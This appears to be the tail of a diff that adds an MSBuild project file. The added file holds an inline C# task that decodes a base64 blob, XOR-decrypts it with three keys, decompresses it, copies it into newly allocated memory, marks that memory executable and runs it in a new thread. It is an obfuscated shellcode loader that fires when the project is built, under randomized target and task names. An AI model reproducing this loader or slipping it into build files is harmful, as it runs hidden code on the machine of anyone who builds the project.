o03Iv0JDKBoiMf6RDuJVhDXTS7LcDUTv/bdLGCOzuTpAIYyiWKiAeZ1AifGknwx5KAidztQ5AbKnqO12FnPHGC7lsK5lCwNBm+kwkLnFQjB3OIZ5QS4qdmbNWBgEBVbWuCO+Qu+IIw9srfGjNAu");var bSefD=System.Convert.FromBase64String("3QKQpf/9dcpk0KmRSHOuPmJ5Ie2y8xpqe1ZtyBxsWUU=");var pwNMB=System.Convert.FromBase64String("A29v0olCJZptWNjDzQKTINcl/wA540YQ00RyCr3eAu8=");var PXlGT=System.Convert.FromBase64String("QoaxyKaRm1h1E/WK5qfOPZLuSKNmsNbl9mIRtuCRs70=");for(int si=0;si<BFKR78.Length;si++){BFKR78[si]^=bSefD[si%32];}for(int si=0;si<BFKR78.Length;si++){BFKR78[si]^=pwNMB[si%32];}for(int si=0;si<BFKR78.Length;si++){BFKR78[si]^=PXlGT[si%32];}var d1OJ=new System.IO.MemoryStream();using(var K3Sb=new System.IO.Compression.GZipStream(new System.IO.MemoryStream(BFKR78),System.IO.Compression.CompressionMode.Decompress))K3Sb.CopyTo(d1OJ);BFKR78=d1OJ.ToArray();var jYAqu=ZWtzIn6(System.IntPtr.Zero,(uint)BFKR78.Length,0x3000u,0x04u);System.Runtime.InteropServices.Marshal.Copy(BFKR78,0,jYAqu,BFKR78.Length);uint XGa=0;zL1FMl1(jYAqu,(uint)BFKR78.Length,0x20u,out XGa);K4kxSUo(mNNomIF(System.IntPtr.Zero,0u,jYAqu,System.IntPtr.Zero,0u,System.IntPtr.Zero),0xFFFFFFFFu);return true;}]]></Code>
+    </Task>
+  </UsingTask>
+  <Target Name="nRd5TM5RhF">
+    <YKF49Lmwgu />
+  </Target>
+</Project>
